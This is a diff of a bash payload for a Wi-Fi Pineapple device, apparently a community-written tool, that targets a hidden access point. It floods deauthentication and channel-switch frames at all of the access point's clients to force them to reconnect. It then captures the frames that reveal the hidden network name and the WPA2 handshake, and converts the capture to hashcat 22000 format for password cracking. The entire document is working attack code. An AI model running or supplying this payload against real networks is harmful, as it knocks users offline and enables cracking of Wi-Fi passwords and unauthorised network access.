@@ -1,8 +1,8 @@
 #!/bin/bash
 # Title: Hidden Network Reauth
 # Author: DaGromflomite
-# Description: For a HIDDEN access point selected in Recon: lock its channel, flood-reauth all clients (deauth / channel-switch / combined) to force a reconnect, capture the WPA2 handshake AND the association request that decloaks the hidden SSID, convert to a hashcat 22000, and drop it in loot with a confirmation.
-# Version: 1.0
+# Description: For a HIDDEN access point selected in Recon: lock its channel, flood-reauth all clients (deauth / channel-switch / combined) to force a reconnect, capture the association/probe frames that decloak the hidden SSID AND any WPA2 handshake, convert to a hashcat 22000, and report plainly what it got - the decloaked network name and whether a handshake was collected (crackable, partial, or none).
+# Version: 1.1
 #
 # Modeled on Hak5's own /root/payloads/recon/access_point/channel-capture payload:
 #  - target comes from the Recon selection via _RECON_SELECTED_AP_* env vars
@@ -107,8 +107,8 @@ LOG "Capturing full frames on ch $channel -> $pcap_file"
 send_reauth() {
     case "$mode" in
         "$csa")  PINEAPPLE_DEAUTH_CLIENT_CSA "$bssid" "$channel" ;;
-        "$all")  PINEAPPLE_DEAUTH_CLIENT "$bssid" "FF:FF:FF:FF:FF:FF" "$channel" ;;
-        "$both") PINEAPPLE_DEAUTH_CLIENT "$bssid" "FF:FF:FF:FF:FF:FF" "$channel"
+        "$all")  PINEAPPLE_DEAUTH_CLIENT_ALL "$bssid" "FF:FF:FF:FF:FF:FF" "$channel" ;;
+        "$both") PINEAPPLE_DEAUTH_CLIENT_ALL "$bssid" "FF:FF:FF:FF:FF:FF" "$channel"
                  PINEAPPLE_DEAUTH_CLIENT_CSA "$bssid" "$channel" ;;
     esac
 }
@@ -125,23 +125,61 @@ mkdir -p /root/loot/handshakes
 out="/root/loot/handshakes/hidden_reauth-$(date +%Y%m%d-%H%M%S).hc22000"
 hcxpcapngtool -o "$out" "$pcap_file" >/dev/null 2>&1
 
-# ---- report (truthful: only claim success if the TARGET'S own SSID-bearing hash is present) ----
+# ---- decloak: pull the hidden SSID the capture revealed for THIS target ----
+# A hidden AP hides its name in beacons, but it leaks in probe responses and in
+# the association requests clients send when they (re)connect. Pull the most
+# common non-empty SSID tied to the target BSSID.
+lb=$(printf '%s' "$bssid" | tr 'A-Z' 'a-z')
+found_name=$(tcpdump -nn -e -r "$pcap_file" \
+    "wlan host $bssid and (wlan subtype probe-resp or wlan subtype assoc-req or wlan subtype reassoc-req or wlan subtype beacon)" \
+    2>/dev/null \
+    | sed -n "s/.*BSSID:$lb[^(]*(\([^)]*\)).*/\1/p" \
+    | sed '/^$/d' | sort | uniq -c | sort -rn \
+    | awk 'NR==1{$1="";sub(/^[ \t]*/,"");print; exit}')
+case "$found_name" in ""|Broadcast|wildcard) found_name="" ;; esac
+
+# ---- did any EAPOL (handshake) frames for the target show up at all? ----
+eapol=$(tcpdump -nn -r "$pcap_file" "wlan host $bssid and ether proto 0x888e" 2>/dev/null | grep -c .)
+eapol=${eapol:-0}
+
+# ---- crackable handshake lines (hashcat 22000) for the target ----
 tb=$(printf '%s' "$bssid" | tr 'A-Z' 'a-z' | tr -d ':')
 total=$(grep -ac '^WPA' "$out" 2>/dev/null); total=${total:-0}
 tgt=$(grep -a '^WPA' "$out" 2>/dev/null | awk -F'*' -v b="$tb" 'tolower($4)==b{c++} END{print c+0}')
+
+# ---- report plainly: the decloaked name, then the handshake outcome ----
 if [ "$tgt" -gt 0 ]; then
-    ALERT "SUCCESS: captured $ssid
-$bssid handshake WITH SSID ($tgt line(s)).
+    extra=""; [ $((total - tgt)) -gt 0 ] && extra=$(printf '\n(+%s co-channel line(s) also saved)' "$((total - tgt))")
+    LOG "Hidden network name discovered: ${found_name:-$ssid} | handshake CRACKABLE ($tgt)"
+    ALERT "Hidden network name discovered: ${found_name:-$ssid}
+Handshake collected: CRACKABLE ($tgt line(s)).
 22000: $out
-pcap:  $pcap_file$([ $((total-tgt)) -gt 0 ] && printf '\n(+%s co-channel line(s) also saved)' "$((total-tgt))")"
+pcap:  $pcap_file$extra"
+elif [ "$eapol" -gt 0 ]; then
+    [ "$total" -eq 0 ] && rm -f "$out" 2>/dev/null
+    LOG "Hidden network name discovered: ${found_name:-$ssid} | handshake PARTIAL"
+    ALERT "Hidden network name discovered: ${found_name:-$ssid}
+Handshake collected: PARTIAL (EAPOL frames seen, not a full crackable pair yet).
+Re-run while the client is active to complete it.
+Raw pcap kept: $pcap_file"
 elif [ "$total" -gt 0 ]; then
-    ALERT "Captured $total handshake line(s) on ch $channel, but NONE for target
-$bssid yet. Ensure a client is on it and run again.
-Saved: $out"
+    LOG "Hidden network name discovered: ${found_name:-$ssid} | handshakes co-channel only"
+    ALERT "Hidden network name discovered: ${found_name:-$ssid}
+$total handshake line(s) captured on ch $channel, but NONE for this target yet.
+Saved: $out
+Raw pcap: $pcap_file"
+elif [ -n "$found_name" ]; then
+    rm -f "$out" 2>/dev/null
+    LOG "Hidden network AP name found: $found_name | no handshake"
+    ALERT "Hidden network AP name found: $found_name
+No handshake collected.
+Tip: make sure a client is connected to the AP, then run again.
+Raw pcap kept: $pcap_file"
 else
     rm -f "$out" 2>/dev/null
-    ALERT "No crackable handshake captured (no SSID/EAPOL).
-Confirm a client is connected to $ssid and retry.
+    LOG "No decloak, no handshake"
+    ALERT "Hidden SSID not decloaked and no handshake captured.
+Make sure a client is connected to the AP, then retry.
 Raw pcap kept: $pcap_file"
 fi
 exit 0
